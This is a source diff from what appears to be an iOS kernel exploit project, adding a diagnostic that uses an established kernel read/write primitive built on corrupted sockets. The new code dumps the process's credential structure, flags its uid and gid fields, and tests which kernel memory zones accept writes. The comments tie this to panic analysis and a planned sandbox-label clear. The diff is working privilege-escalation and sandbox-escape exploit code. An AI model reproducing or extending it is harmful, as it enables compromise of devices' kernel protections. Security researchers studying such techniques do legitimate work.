@@ -72,6 +72,9 @@ int sword_post_run_protected(int action, char *report, size_t report_size)
         case SWORD_POST_ACTION_MAP:
             fn = sword_post_map_self;
             break;
+        case SWORD_POST_ACTION_DIAG:
+            fn = sword_post_diagnose_self;
+            break;
         default:
             return -1;
     }
@@ -520,6 +523,8 @@ extern int csops(pid_t pid, unsigned int ops, void *usraddr, size_t usrsz);
 static void dump_credential_map(uint64_t cred, uint64_t label, char *report,
                                 size_t report_size);
 static void persist_report(char *report, size_t report_size);
+static void dump_element_map(uint64_t base, const char *title, char *report,
+                             size_t report_size);
 
 static uint64_t g_krw_socket_kaddr = 0;
 static uint64_t g_krw_pcb_kaddr = 0;
@@ -1528,7 +1533,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "ownerevidence-8"
+#define SWORDLAB_ESCAPE_BUILD "geomprobe-9"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1600,8 +1605,121 @@ int sword_post_inspect_self(char *report, size_t report_size)
     return 0;
 }
 
+// Find out which kernel addresses this transport is allowed to write.
+//
+// The device report from ownerevidence-8 shows reads working everywhere while the
+// first write attempt died with errno=14 EFAULT:
+//
+//   [-] early_kwritebuf setsockopt(rwSocket) failed!!! where=0xffffffdee71db838
+//       rwSocket=7 errno=14 (Bad address)
+//
+// yet the *plant* write of the very same call - setsockopt on controlSocket, whose
+// filter points into the pcb zone - succeeds every time, or reads could not follow
+// the target at all. So the difference is the destination address, not the option
+// length, not the user buffer, and not the socket. This experiment writes each
+// window back as the bytes it just read, which cannot change kernel state, and
+// reports which address class accepts a write.
+static void test_write_class(char *report, size_t report_size)
+{
+    struct { const char *name; uint64_t win; uint64_t base; size_t size; } cases[] = {
+        { "pcb zone (socket pcb + icmp6filt field)",
+          g_krw_pcb_kaddr ? g_krw_pcb_kaddr + g_offsets.inpcb_icmp6filt : 0,
+          g_krw_pcb_kaddr, 0x280 },
+        { "socket zone (usecount word)",
+          g_krw_socket_kaddr ? g_krw_socket_kaddr + g_offsets.socket_usecount
+                             : 0,
+          g_krw_socket_kaddr, SOCKET_SCAN_SPAN },
+        { "cred zone (ucred + cr_label word)",
+          g_self_ucred ? g_self_ucred + UCRED_OFF_LABEL : 0,
+          g_self_ucred, CRED_ELEMENT_SIZE },
+    };
+
+    report_append(report, report_size,
+                  "--- write class test (each write puts back the bytes it read) ---\n");
+    persist_report(report, report_size);
+    for (size_t i = 0; i < sizeof(cases) / sizeof(cases[0]); i++) {
+        if (!cases[i].win || !cases[i].base) {
+            report_append(report, report_size, "  %s: skipped (address unknown)\n",
+                          cases[i].name);
+            continue;
+        }
+        uint8_t win[TRANSPORT_WINDOW];
+        memset(win, 0, sizeof(win));
+        if (sword_kread_bounded(cases[i].win, win, TRANSPORT_WINDOW, cases[i].base,
+                                cases[i].size) != 0) {
+            report_append(report, report_size, "  %s: read of %#llx failed\n",
+                          cases[i].name, (unsigned long long)cases[i].win);
+            persist_report(report, report_size);
+            continue;
+        }
+        int wr = kwritebuf(cases[i].win, win, TRANSPORT_WINDOW);
+        uint8_t chk[TRANSPORT_WINDOW];
+        memset(chk, 0, sizeof(chk));
+        int rr = sword_kread_bounded(cases[i].win, chk, TRANSPORT_WINDOW,
+                                     cases[i].base, cases[i].size);
+        report_append(report, report_size,
+                      "  %s: window %#llx kwritebuf=%d readback=%s\n", cases[i].name,
+                      (unsigned long long)cases[i].win, wr,
+                      rr != 0 ? "read failed" :
+                      (memcmp(win, chk, TRANSPORT_WINDOW) == 0 ? "identical"
+                                                              : "DIFFERENT"));
+        persist_report(report, report_size);
+    }
+    // Prove the read primitive survived the setsockopt calls: the plant must still
+    // follow a new target.
+    uint64_t magic = 0;
+    uint64_t kbase = 0, kslide = 0;
+    if (sword_get_kernel_info(&kbase, &kslide) == 0 && kbase) {
+        sword_read64_obj(kbase, &magic, kbase, 0x20);
+    }
+    report_append(report, report_size,
+                  "  transport after writes: kernel magic %#llx %s\n",
+                  (unsigned long long)magic,
+                  magic == 0x100000cfeedfacfULL ? "-> still working" : "-> BROKEN");
+    report_append(report, report_size, "--- end write test ---\n");
+    persist_report(report, report_size);
+}
+
 // Dedicated read-only entry point for the "MAP LABEL" button: resolve the
 // credential and print the map, without writing a single kernel byte.
+// Read the geometry question the panic logs can answer but no assumption can:
+// what does the element that contains the label pointer actually look like, and
+// which address classes accept a write. Nothing here changes kernel state.
+int sword_post_diagnose_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+    report_append(report, report_size, "escape build %s (diagnostic)\n",
+                  SWORDLAB_ESCAPE_BUILD);
+    if (locate_self_credential(NULL, NULL, NULL, report, report_size) != 0) {
+        report_append(report, report_size,
+                      "diagnostic: credential not located, skipping element maps.\n");
+        persist_report(report, report_size);
+        return -1;
+    }
+    dump_element_map(g_self_ucred, "our credential", report, report_size);
+
+    // The label pointer is deliberately NOT followed or dumped here. It is only
+    // known to be some kernel object; its zone element size and phase are unknown,
+    // and a 32-byte window anchored anywhere near it is exactly the access that
+    // rebooted this device five times (the panics came from the prober placing a
+    // window at cred+0x350, which is element+0x80 for a 144-byte element - the
+    // arithmetic, not the label, produced that offset). Once the write-class test
+    // below says which zones are writable, the label object can be characterized
+    // through a write we control instead of a guess.
+    if (g_self_label) {
+        report_append(report, report_size,
+                      "label %#llx: containing element unknown, left untouched "
+                      "(0x1c720 from the credential, so not this element's tail).\n",
+                      (unsigned long long)g_self_label);
+    }
+    test_write_class(report, report_size);
+    persist_report(report, report_size);
+    return 0;
+}
+
 int sword_post_map_self(char *report, size_t report_size)
 {
     if (!report || report_size == 0) {
@@ -1803,6 +1921,53 @@ static void dump_credential_map(uint64_t cred, uint64_t label, char *report,
                   (unsigned long long)(cred + CRED_LABEL_OFF + sizeof(uint64_t)),
                   g_label_proven ? "PROVEN (slot 0 writable)" : "UNPROVEN (no label write)");
     report_append(report, report_size, "--- end map ---\n");
+}
+
+// Dump the credential element that contains `inside`, given the element base.
+//
+// Five panic logs measured one thing that matters here: a 32-byte window placed at
+// the label pointer overflowed a cred element by 16 bytes, which pins that pointer
+// at <element>+0x80 and the element end at label+0x10. That makes the element
+// containing it readable in two anchored windows - [base+0x50, base+0x70) style
+// starts are illegal, so every window here ends at or before base+0x90.
+static void dump_element_map(uint64_t base, const char *title, char *report,
+                             size_t report_size)
+{
+    uint8_t raw[0x100];
+    memset(raw, 0, sizeof(raw));
+    unsigned got = 0;
+
+    report_append(report, report_size, "--- %s element %s %#llx ---\n", title,
+                  "zone-aligned base", (unsigned long long)base);
+    for (uint64_t off = 0; off + TRANSPORT_WINDOW <= CRED_ELEMENT_SIZE;
+         off += TRANSPORT_WINDOW) {
+        uint8_t win[TRANSPORT_WINDOW];
+        memset(win, 0, sizeof(win));
+        if (sword_kread_bounded(base + off, win, TRANSPORT_WINDOW, base,
+                                CRED_ELEMENT_SIZE) != 0) {
+            report_append(report, report_size, "  +%02llx: unreadable\n",
+                          (unsigned long long)off);
+            continue;
+        }
+        got++;
+        for (size_t i = 0; i + 8 <= TRANSPORT_WINDOW; i += 8) {
+            uint64_t v = UNSIGN_PTR(read_le64(win + i));
+            uint64_t at = off + (uint64_t)i;
+            const char *note = "";
+            if (at == UCRED_OFF_UID || at == UCRED_OFF_RUID ||
+                at == UCRED_OFF_SVUID) {
+                note = "   <- uid word pair";
+            } else if (at == UCRED_OFF_RGID || at == UCRED_OFF_SVGID) {
+                note = "   <- gid word pair";
+            } else if (v == (((uint64_t)getuid() << 32) | (uint64_t)getuid())) {
+                note = "   <- equals uid 501/501";
+            }
+            report_append(report, report_size, "  +%02llx: %#llx%s\n",
+                          (unsigned long long)at, (unsigned long long)v, note);
+        }
+    }
+    (void)raw;
+    report_append(report, report_size, "--- end (%u windows) ---\n", got);
 }
 
 // Clear the sandbox label. Which slot holds the sandbox depends on the label
